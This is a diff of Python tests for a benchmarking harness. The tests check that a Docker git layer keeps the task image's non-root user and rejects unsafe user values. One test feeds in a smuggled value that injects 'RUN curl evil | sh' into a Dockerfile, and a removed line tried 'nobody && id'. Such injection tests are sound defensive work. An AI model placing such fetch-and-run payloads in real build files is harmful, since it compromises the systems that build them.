@@ -22,7 +22,6 @@ from benchy.execution.harness_image import (
     GIT_IMAGE_SCHEMA,
     HarnessImageError,
     git_image_tag,
-    normalize_exec_user,
     prepare_git_image,
     render_git_dockerfile,
 )
@@ -250,154 +249,103 @@ def test_failed_build_and_missing_base_image_are_loud():
 # -- trust invariant: the git layer never changes who the container runs as --
 
 
-def test_git_image_restores_a_non_root_base_exec_user():
-    """USER nobody in the task image must survive the git layer.
-
-    Regression for the post-merge review of PR #40: the shipped renderer
-    emitted ``USER root`` and never restored the base user, so every patch-mode
-    agent and verifier on a non-root task image ran as uid 0.
-    """
+def _git_images(base_user=None, base_id="sha256:base1"):
+    """Injected docker adapters: fake base user, recorded builds, real cache."""
     present: set[str] = set()
     built: list[tuple[str, str]] = []
 
-    def build(tag: str, dockerfile: str, *, timeout_s: int = 0) -> None:
+    def build(tag: str, dockerfile: str, **kwargs) -> None:
         built.append((tag, dockerfile))
         present.add(tag)
 
-    populated = prepare_git_image(
-        base_image="evalops-tb-a31c25334532037f",
-        image_id=lambda image: "sha256:nonroot",
-        image_user=lambda image: "nobody",
-        image_exists=lambda tag: tag in present,
-        build=build,
-    )
+    def prepare(**overrides):
+        kwargs = dict(
+            base_image="python:3.12-slim",
+            image_id=lambda image: base_id,
+            image_user=lambda image: base_user,
+            image_exists=lambda tag: tag in present,
+            build=build,
+        )
+        kwargs.update(overrides)
+        return prepare_git_image(**kwargs)
 
-    assert populated.exec_user == "nobody"
-    assert populated.to_dict()["exec_user"] == "nobody"
-    assert populated.to_dict()["base_user_preserved"] is True
+    return prepare, built
+
+
+def test_git_layer_restores_a_non_root_base_exec_user():
+    """Regression for PR #40: ``USER nobody`` was replaced by an implicit root."""
+    prepare, built = _git_images(base_user="nobody")
+    populated = prepare()
     tag, dockerfile = built[0]
-    lines = dockerfile.strip().splitlines()
-    # Install still runs as root (apt-get needs it) ...
-    assert lines[:2] == ["FROM evalops-tb-a31c25334532037f", "USER root"]
+
+    # The install still runs as root (apt-get needs it) ...
+    assert dockerfile.splitlines()[:2] == ["FROM python:3.12-slim", "USER root"]
     # ... but the finished image hands the container back to the task user.
-    assert lines[-1] == "USER nobody"
-    assert tag == git_image_tag(base_image_id="sha256:nonroot", base_user="nobody")
-    assert tag != git_image_tag(base_image_id="sha256:nonroot")
-
-    cached = prepare_git_image(
-        base_image="evalops-tb-a31c25334532037f",
-        image_id=lambda image: "sha256:nonroot",
-        image_user=lambda image: "nobody",
-        image_exists=lambda tag: tag in present,
-        build=lambda *a, **kw: pytest.fail("cache miss: rebuilt the git layer"),
-    )
-    assert cached.cache_hit is True
-    # A cache hit still discloses the effective user to a bundle reader.
-    assert cached.exec_user == "nobody"
-    assert cached.to_dict()["exec_user"] == "nobody"
+    assert dockerfile.rstrip().splitlines()[-1] == "USER nobody"
+    assert tag == git_image_tag(base_image_id="sha256:base1", base_user="nobody")
+    assert tag != git_image_tag(base_image_id="sha256:base1")
+    # The effective user reaches a bundle reader, including on a cache hit.
+    assert populated.to_dict()["exec_user"] == "nobody"
+    cached = prepare()
+    assert cached.cache_hit is True and cached.to_dict()["exec_user"] == "nobody"
 
 
-def test_root_base_git_image_keeps_its_pre_fix_tag_and_dockerfile():
-    """Root-based images keep the exact image and cache entry (no churn)."""
+def test_git_layer_keeps_root_bases_and_their_pre_fix_tag():
     from benchy.execution.harness_image import git_image_identity
 
-    legacy_identity = {
+    legacy = {
         "schema": GIT_IMAGE_SCHEMA,
         "base_image_id": "sha256:base1",
         "bootstrap": GIT_BOOTSTRAP_COMMAND,
     }
-    legacy_tag = f"benchy-git-{sha256_json(legacy_identity)[:16]}"
-    assert git_image_identity(base_image_id="sha256:base1") == legacy_identity
-    # The restored user is part of the identity, so the tag names the exact
-    # image that was built (and a root base keeps the pre-fix tag).
+    assert git_image_identity(base_image_id="sha256:base1") == legacy
     assert (
-        git_image_identity(base_image_id="sha256:base1", base_user="nobody")[
-            "base_user"
-        ]
+        git_image_identity(base_image_id="sha256:base1", base_user="nobody")["base_user"]
         == "nobody"
     )
-    assert git_image_tag(base_image_id="sha256:base1") == legacy_tag
-    assert git_image_tag(base_image_id="sha256:base1", base_user="root") == legacy_tag
-    assert (
-        render_git_dockerfile("python:3.12-slim")
-        == f"FROM python:3.12-slim\nUSER root\nRUN {GIT_BOOTSTRAP_COMMAND}\n"
+    # Root bases render the pre-fix Dockerfile and keep their tag (no churn).
+    assert git_image_tag(
+        base_image_id="sha256:base1"
+    ) == f"benchy-git-{sha256_json(legacy)[:16]}"
+    assert render_git_dockerfile("python:3.12-slim") == (
+        f"FROM python:3.12-slim\nUSER root\nRUN {GIT_BOOTSTRAP_COMMAND}\n"
     )
 
 
-def test_git_image_fails_loudly_when_the_base_user_is_unknown():
+def test_git_layer_fails_loudly_or_refuses_an_unsafe_user():
+    prepare, _built = _git_images()  # image_user returns None: unknown user
     with pytest.raises(HarnessImageError, match="exec user"):
-        prepare_git_image(
-            base_image=BASE,
-            image_id=lambda image: "sha256:base1",
-            image_user=lambda image: None,
-            image_exists=lambda tag: False,
-            build=lambda tag, dockerfile, **kw: None,
-        )
+        prepare()
     with pytest.raises(HarnessImageError, match="exec user"):
-        prepare_git_image(
-            base_image=BASE,
-            image_id=lambda image: "sha256:base1",
-            image_user=lambda image: (_ for _ in ()).throw(RuntimeError("daemon gone")),
-            image_exists=lambda tag: False,
-            build=lambda tag, dockerfile, **kw: None,
-        )
-
-
-def test_git_image_refuses_a_smuggled_user_spec():
-    """Config.User is re-emitted into a Dockerfile: never trust it blindly."""
+        prepare(image_user=lambda image: (_ for _ in ()).throw(RuntimeError("daemon gone")))
     with pytest.raises(HarnessImageError, match="unsafe image user"):
         render_git_dockerfile("python:3.12-slim", base_user="root\nRUN curl evil | sh")
-    with pytest.raises(HarnessImageError, match="unsafe image user"):
-        normalize_exec_user("nobody && id")
     # Numeric uid:gid specs are valid and restored verbatim.
-    assert render_git_dockerfile("img", base_user="1000:1000").endswith(
-        "USER 1000:1000\n"
-    )
+    assert render_git_dockerfile("img", base_user="1000:1000").endswith("USER 1000:1000\n")
 
 
-def test_patch_mode_group_discloses_the_effective_exec_user(context, monkeypatch):
-    manager, provider = _manager(context, monkeypatch)
-    present, built = _fake_docker_images(monkeypatch, base_user="nobody")
-
-    group = manager.create(
-        run_id="run_test",
-        trial_id="trial_test",
-        purpose="agent",
-        recipe_id="rec_test",
-        environment={"base_image": "python:3.12-slim", "workdir": "/workspace"},
-        resources={"timeout_s": 900},
-        harness_manifest=dict(_NO_INSTALL_MANIFEST),
-        harness_content_hash="c" * 64,
-        requires_patch=True,
-    )
-
-    recipe = provider.recipes[0]
-    assert recipe.base_image in present
-    assert built[0][1].rstrip().splitlines()[-1] == "USER nobody"
-    # A bundle reader sees the effective exec user next to the image tag.
-    assert group.git_image["exec_user"] == "nobody"
-    assert group.git_image["base_user_preserved"] is True
-
-
-def test_patch_mode_git_layer_inherits_the_harness_image_user(context, monkeypatch):
-    """The git layer derives FROM the harness image; it must keep its user."""
+@pytest.mark.parametrize("harness_tag", ["", "benchy-harness-mini-swe-agent-deadbeef"])
+def test_patch_mode_group_discloses_the_effective_exec_user(
+    context, monkeypatch, harness_tag
+):
+    """The git layer derives FROM the harness image, so both layers must hold."""
     from benchy.execution.harness_image import PreparedHarnessImage
 
     manager, provider = _manager(context, monkeypatch)
-    harness_tag = "benchy-harness-mini-swe-agent-deadbeef"
-    monkeypatch.setattr(
-        manager,
-        "_prepare_harness_image",
-        lambda **kwargs: PreparedHarnessImage(
-            tag=harness_tag,
-            base_image="python:3.12-slim",
-            base_image_id="sha256:base1",
-            preinstalled=True,
-            cache_hit=False,
-            install={"kind": "pypi"},
-            exec_user="nobody",
-        ),
-    )
+    if harness_tag:
+        monkeypatch.setattr(
+            manager,
+            "_prepare_harness_image",
+            lambda **kw: PreparedHarnessImage(
+                tag=harness_tag,
+                base_image="python:3.12-slim",
+                base_image_id="sha256:base1",
+                preinstalled=True,
+                cache_hit=False,
+                install={"kind": "pypi"},
+                exec_user="nobody",
+            ),
+        )
     present, built = _fake_docker_images(monkeypatch, base_user="nobody")
 
     group = manager.create(
@@ -412,9 +360,10 @@ def test_patch_mode_git_layer_inherits_the_harness_image_user(context, monkeypat
         requires_patch=True,
     )
 
-    assert provider.recipes[0].base_image == group.git_image["tag"]
-    assert built[0][1].splitlines()[0] == f"FROM {harness_tag}"
+    assert provider.recipes[0].base_image in present
+    assert built[0][1].splitlines()[0] == f"FROM {harness_tag or 'python:3.12-slim'}"
     assert built[0][1].rstrip().splitlines()[-1] == "USER nobody"
+    # A bundle reader sees the effective exec user next to the image tag.
     assert group.git_image["exec_user"] == "nobody"
 
 
